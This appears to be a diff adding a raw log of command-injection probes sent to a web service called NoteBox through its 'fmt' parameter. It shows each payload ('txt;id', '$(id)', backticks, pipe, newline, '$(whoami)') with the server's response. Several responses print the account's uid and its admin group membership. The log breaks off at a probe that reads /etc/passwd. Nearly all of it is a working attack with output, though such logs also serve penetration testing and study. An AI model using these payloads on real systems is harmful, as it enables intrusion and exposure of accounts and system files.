@@ -1,0 +1,98 @@
+--- fmt=[txt;id] ---
+HTTP/1.0 200 OK
+Server: NoteBox/0.9 Python/3.13.2
+Date: Wed, 23 Dec 2026 17:19:30 GMT
+Content-Type: text/plain; charset=utf-8
+Content-Length: 359
+Cache-Control: no-store
+
+uid=501(ks_128) gid=20(staff) groups=20(staff),12(everyone),61(localaccounts),79(_appserverusr),80(admin),81(_appserveradm),98(_lpadmin),33(_appstore),100(_lpoperator),204(_developer),250(_analyticsusers),395(com.apple.access_ftp),398(com.apple.access_screensharing),399(com.apple.access_ssh),400(com.apple.access_remote_a
+
+--- fmt=[$(id)] ---
+HTTP/1.0 200 OK
+Server: NoteBox/0.9 Python/3.13.2
+Date: Wed, 23 Dec 2026 17:19:30 GMT
+Content-Type: text/plain; charset=utf-8
+Content-Length: 44
+Cache-Control: no-store
+
+/bin/sh: uid=501(ks_128): command not found
+
+
+--- fmt=[`id`] ---
+HTTP/1.0 200 OK
+Server: NoteBox/0.9 Python/3.13.2
+Date: Wed, 23 Dec 2026 17:19:30 GMT
+Content-Type: text/plain; charset=utf-8
+Content-Length: 44
+Cache-Control: no-store
+
+/bin/sh: uid=501(ks_128): command not found
+
+
+--- fmt=[txt|id] ---
+HTTP/1.0 200 OK
+Server: NoteBox/0.9 Python/3.13.2
+Date: Wed, 23 Dec 2026 17:19:30 GMT
+Content-Type: text/plain; charset=utf-8
+Content-Length: 359
+Cache-Control: no-store
+
+uid=501(ks_128) gid=20(staff) groups=20(staff),12(everyone),61(localaccounts),79(_appserverusr),80(admin),81(_appserveradm),98(_lpadmin),33(_appstore),100(_lpoperator),204(_developer),250(_analyticsusers),395(com.apple.access_ftp),398(com.apple.access_screensharing),399(com.apple.access_ssh),400(com.apple.access_remote_a
+
+--- fmt=[upper;id] ---
+HTTP/1.0 200 OK
+Server: NoteBox/0.9 Python/3.13.2
+Date: Wed, 23 Dec 2026 17:19:30 GMT
+Content-Type: text/plain; charset=utf-8
+Content-Length: 359
+Cache-Control: no-store
+
+uid=501(ks_128) gid=20(staff) groups=20(staff),12(everyone),61(localaccounts),79(_appserverusr),80(admin),81(_appserveradm),98(_lpadmin),33(_appstore),100(_lpoperator),204(_developer),250(_analyticsusers),395(com.apple.access_ftp),398(com.apple.access_screensharing),399(com.apple.access_ssh),400(com.apple.access_remote_a
+
+--- fmt=[txt%0Aid] ---
+HTTP/1.0 200 OK
+Server: NoteBox/0.9 Python/3.13.2
+Date: Wed, 23 Dec 2026 17:19:30 GMT
+Content-Type: text/plain; charset=utf-8
+Content-Length: 359
+Cache-Control: no-store
+
+uid=501(ks_128) gid=20(staff) groups=20(staff),12(everyone),61(localaccounts),79(_appserverusr),80(admin),81(_appserveradm),98(_lpadmin),33(_appstore),100(_lpoperator),204(_developer),250(_analyticsusers),395(com.apple.access_ftp),398(com.apple.access_screensharing),399(com.apple.access_ssh),400(com.apple.access_remote_a
+
+--- fmt=[md&id] ---
+HTTP/1.0 200 OK
+Server: NoteBox/0.9 Python/3.13.2
+Date: Wed, 23 Dec 2026 17:19:30 GMT
+Content-Type: text/plain; charset=utf-8
+Content-Length: 38
+Cache-Control: no-store
+
+- Milk, eggs, coffee beans, oat milk.
+
+
+--- fmt=[bogus] ---
+HTTP/1.0 200 OK
+Server: NoteBox/0.9 Python/3.13.2
+Date: Wed, 23 Dec 2026 17:19:30 GMT
+Content-Type: text/plain; charset=utf-8
+Content-Length: 34
+Cache-Control: no-store
+
+/bin/sh: bogus: command not found
+
+
+--- fmt=[txt$(whoami)] ---
+HTTP/1.0 200 OK
+Server: NoteBox/0.9 Python/3.13.2
+Date: Wed, 23 Dec 2026 17:19:31 GMT
+Content-Type: text/plain; charset=utf-8
+Content-Length: 38
+Cache-Control: no-store
+
+/bin/sh: txtks_128: command not found
+
+
+--- fmt=[txt;cat /etc/passwd] ---
+
+
